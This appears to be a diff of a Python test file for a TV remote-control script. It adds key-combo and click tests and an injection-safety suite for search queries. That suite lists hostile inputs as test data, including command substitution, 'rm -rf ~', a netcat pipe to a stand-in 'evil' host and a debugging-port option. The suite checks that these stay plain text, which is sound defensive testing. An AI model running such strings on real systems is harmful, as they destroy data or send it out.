@@ -4,12 +4,13 @@
 Every action is a constant name; anything else - an extra word, an argument, a shell character -
 is refused. Runs anywhere (the X / PulseAudio calls are recorded, never executed).
 
-Run: python test_tv_command.py
+Run: python test_tv_command.py   (stdlib only)
 """
 import importlib.util
 import os
 import unittest
 from pathlib import Path
+from urllib.parse import quote, urlsplit, parse_qs
 
 if not hasattr(os, "getuid"):  # Windows test runs
     os.getuid = lambda: 1000
@@ -46,6 +47,12 @@ class RemoteActions(unittest.TestCase):
             self.rec.calls.clear()
             self.assertEqual(self.call(name)[0][:3], ("xdotool", "key", "--clearmodifiers"))
 
+    def test_browser_tab_keys(self):
+        # Thread 0f756720: Ctrl+W closes the tab, Ctrl+Page Down = next tab, Ctrl+Page Up = previous tab.
+        for name, combo in (("key-close-tab", "ctrl+w"), ("key-next-tab", "ctrl+Page_Down"), ("key-prev-tab", "ctrl+Page_Up")):
+            self.rec.calls.clear()
+            self.assertEqual(self.call(name), [("xdotool", "key", "--clearmodifiers", combo)])
+
     def test_mouse(self):
         self.assertEqual(self.call("mouse-left-far"), [("xdotool", "mousemove_relative", "--", "-300", "0")])
 
@@ -71,6 +78,10 @@ class RemoteActions(unittest.TestCase):
             self.rec.calls.clear()
             self.call("skip-intro")
             self.assertEqual(acts(), [("xdotool", "mousemove", "1848", "992"), ("xdotool", "click", "1"), home])
+            # Long press on Skip intro (thread 61c43180): same x, distance to the bottom edge halved (88 -> 44 px).
+            self.rec.calls.clear()
+            self.call("skip-intro-low")
+            self.assertEqual(acts(), [("xdotool", "mousemove", "1848", "1036"), ("xdotool", "click", "1"), home])
         finally:
             tv.time.sleep = real_sleep
 
@@ -83,6 +94,43 @@ class RemoteActions(unittest.TestCase):
             with self.assertRaises(RuntimeError, msg=bad):
                 tv.main(bad)
         self.assertEqual(self.rec.calls, [])
+
+
+# AGENTIC SEARCH injection safety (personal-CRM thread 6446f671), moved here from MintTV_Setup tv-agent/.
+def token(words):
+    """What the PC tray sends: .NET Uri.EscapeDataString = RFC 3986 unreserved kept, rest %XX."""
+    return quote(words, safe="-._~")
+
+
+class ParseQuery(unittest.TestCase):
+    def test_round_trip(self):
+        for words in ["lofi", "weather Tbilisi", "Ночь дурака", "a&b=c#d?e/f", "it's \"quoted\""]:
+            self.assertEqual(tv.parse_query(token(words)), words)
+
+    def test_shell_and_option_text_stays_data(self):
+        hostile = ["$(reboot)", "`id`; rm -rf ~", "--remote-debugging-port=9222", "x | nc evil 1",
+                   "https://evil.example/", "stremio:///detail/x"]
+        for words in hostile:
+            self.assertEqual(tv.parse_query(token(words)), words)
+            for url in (tv.chrome_search_url(words), tv.youtube_results_url(words)):
+                parts = urlsplit(url)
+                self.assertIn(parts.netloc, {"www.google.com", "www.youtube.com"})
+                self.assertEqual(list(parse_qs(parts.query).values()), [[words]])
+            self.assertTrue(tv.stremio_search_url(words).startswith("stremio:///search?search="))
+            self.assertNotIn(" ", tv.stremio_search_url(words))
+
+    def test_rejects_raw_or_broken_tokens(self):
+        for bad in ["", "two words", "a;b", "a$b", "%ZZ", "%ff%fe", "%07bell", "%00", "%20%20", "x" * 1801,
+                    token("y" * (tv.MAX_QUERY + 1))]:
+            with self.assertRaises(RuntimeError, msg=bad):
+                tv.parse_query(bad)
+
+    def test_whitespace_collapses(self):
+        self.assertEqual(tv.parse_query(token("  lofi \t hip  hop ")), "lofi hip hop")
+        self.assertEqual(tv.parse_query("%0Arm%0D%0Ax"), "rm x")  # a newline is a space, never a second command
+
+    def test_only_known_search_actions(self):
+        self.assertEqual(tv.SEARCH_ACTIONS, {"youtube-search-play", "stremio-search", "chrome-search"})
 
 
 if __name__ == "__main__":
